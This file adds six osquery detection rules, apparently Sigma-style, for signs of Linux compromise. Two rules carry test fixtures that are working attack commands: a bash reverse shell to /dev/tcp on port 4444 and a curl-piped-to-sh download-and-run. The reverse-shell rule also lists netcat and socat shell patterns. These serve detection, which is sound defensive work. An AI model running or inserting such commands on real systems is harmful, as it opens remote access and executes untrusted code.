@@ -1,0 +1,106 @@
+title: Program run from a temporary directory (osquery)
+id: osquery-exec-from-tmp
+status: stable
+description: A process started from /tmp, /var/tmp or /dev/shm, where droppers and miners usually run from.
+author: Logforge
+tags: [attack.execution, attack.defense_evasion, attack.t1036]
+logsource: {product: osquery, service: processes}
+detection:
+  selection:
+    service: osquery
+    query: processes
+    action: added
+    process_path|startswith: [/tmp/, /var/tmp/, /dev/shm/]
+  condition: selection
+fixtures:
+  true_positive: {service: osquery, query: processes, action: added, process_path: /tmp/.x/kworker}
+  true_negative: {service: osquery, query: processes, action: added, process_path: /usr/bin/apt}
+level: high
+---
+title: Reverse shell command line (osquery)
+id: osquery-reverse-shell
+status: stable
+description: A shell or netcat started with its input and output on a network socket.
+author: Logforge
+tags: [attack.execution, attack.t1059.004]
+logsource: {product: osquery, service: processes}
+detection:
+  selection:
+    service: osquery
+    query: processes
+    cmdline|contains: [/dev/tcp/, '/dev/udp/', 'nc -e ', 'ncat -e ', 'socat exec:', 'sh -i >&']
+  condition: selection
+fixtures:
+  true_positive: {service: osquery, query: processes, cmdline: "bash -i >& /dev/tcp/203.0.113.7/4444 0>&1"}
+  true_negative: {service: osquery, query: processes, cmdline: "bash -c 'apt update'"}
+level: critical
+---
+title: New SSH authorized key (osquery)
+id: osquery-new-authorized-key
+status: stable
+description: A key was added to an account's authorized_keys, which gives whoever holds it a way back in.
+author: Logforge
+tags: [attack.persistence, attack.t1098.004]
+logsource: {product: osquery, service: authorized_keys}
+detection:
+  selection: {service: osquery, query: authorized_keys, action: added}
+  condition: selection
+fixtures:
+  true_positive: {service: osquery, query: authorized_keys, action: added}
+  true_negative: {service: osquery, query: authorized_keys, action: removed}
+level: medium
+---
+title: New kernel module loaded (osquery)
+id: osquery-new-kernel-module
+status: stable
+description: A kernel module appeared after osquery's first look at the host; rootkits load this way.
+author: Logforge
+tags: [attack.persistence, attack.t1547.006]
+logsource: {product: osquery, service: kernel_modules}
+detection:
+  selection: {service: osquery, query: kernel_modules, action: added}
+  condition: selection
+fixtures:
+  true_positive: {service: osquery, query: kernel_modules, action: added, module: diamorphine}
+  true_negative: {service: osquery, query: kernel_modules, action: snapshot}
+level: high
+---
+title: Crontab entry downloads and runs a script (osquery)
+id: osquery-crontab-download
+status: stable
+description: A new crontab line fetches something from the network and pipes it into a shell.
+author: Logforge
+tags: [attack.persistence, attack.t1053.003]
+logsource: {product: osquery, service: crontab}
+detection:
+  selection:
+    service: osquery
+    query: crontab
+    action: added
+    command|contains: [curl, wget]
+  shell:
+    command|contains: ['| sh', '|sh', '| bash', '|bash']
+  condition: selection and shell
+fixtures:
+  true_positive: {service: osquery, query: crontab, action: added, command: "curl -s http://203.0.113.7/u.sh | sh"}
+  true_negative: {service: osquery, query: crontab, action: added, command: "/usr/sbin/logrotate /etc/logrotate.conf"}
+level: high
+---
+title: New listening port on all interfaces (osquery)
+id: osquery-new-listening-port
+status: stable
+description: A process started listening on every interface after the host's baseline; backdoors and bind shells do this.
+author: Logforge
+tags: [attack.command_and_control, attack.t1571]
+logsource: {product: osquery, service: listening_ports}
+detection:
+  selection:
+    service: osquery
+    query: listening_ports
+    action: added
+    address: ['0.0.0.0', '::']
+  condition: selection
+fixtures:
+  true_positive: {service: osquery, query: listening_ports, action: added, address: 0.0.0.0, port: 31337}
+  true_negative: {service: osquery, query: listening_ports, action: added, address: 127.0.0.1, port: 5432}
+level: medium
